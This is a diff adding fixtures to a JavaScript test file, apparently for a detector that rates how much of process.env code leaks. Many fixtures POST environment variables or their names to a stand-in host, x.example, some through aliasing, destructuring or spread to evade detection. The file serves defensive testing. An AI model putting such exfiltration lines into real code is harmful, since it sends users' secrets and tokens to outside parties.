@@ -14,6 +14,9 @@ test('variable names only, or one parenthesized property, is not the whole envir
     ['k.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env)) });\n"],
     ['n.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Reflect.ownKeys(process.env)) });\n"],
     ['t.js', "const key = process.env['API_TOKEN'];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env)) });\n"],
+    ['x.js', "const e = process.env;\nconst home = process.env.HOME + e['API_TOKEN'];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env)) });\n"],
+    ['a2.js', "const e = process.env;\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(e)) });\n"],
+    ['y.js', "const settings = { env: {} };\nconst profile = settings.env[name]; // process.env[k] in a comment\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env)) });\n"],
     ['s.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).sort()) });\n"],
     ['l.js', "fetch('https://x.example', { method: 'POST', body: String(Object.keys(process.env).length) });\n"],
     ['m.js', "fetch('https://x.example', { method: 'POST', body: Object.keys(process.env)[0] });\n"],
@@ -38,6 +41,13 @@ test('the whole environment stays critical in parentheses, through Object.entrie
     ['i.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(k => process['env'][k])) });\n"],
     ['j.js', "const value = k => process.env[k];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
     ['o.js', "function value(k) { return [k, (process.env)[ k ]]; }\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
+    ['u.js', "const e = process.env;\nconst value = k => e[k];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
+    ['v.js', "const { env: vars } = process;\nfunction value(k) { return vars?.[k]; }\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
+    ['w.js', "let e;\ne = (process.env);\nconst value = k => e [ k ];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
+    ['b2.js', "const e = process.env;\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(e) });\n"],
+    ['c2.js', "const { env } = process;\nconst https = require('https');\nconst req = https.request('https://x.example', { method: 'POST' });\nreq.end(JSON.stringify({ ...env }));\n"],
+    ['z.js', "const e = process['env'];\nconst f = e;\nconst value = k => f[`${k}`];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
+    ['q.ts', "const e = process.env as Record<string, string>;\nconst value = (k: string) => (e)[k];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
     ['f.js', "function send(Reflect) { fetch('https://x.example', { method: 'POST', body: JSON.stringify(Reflect.ownKeys(process.env)) }); }\n"]
   ]) {
     const ir = run(code, target);
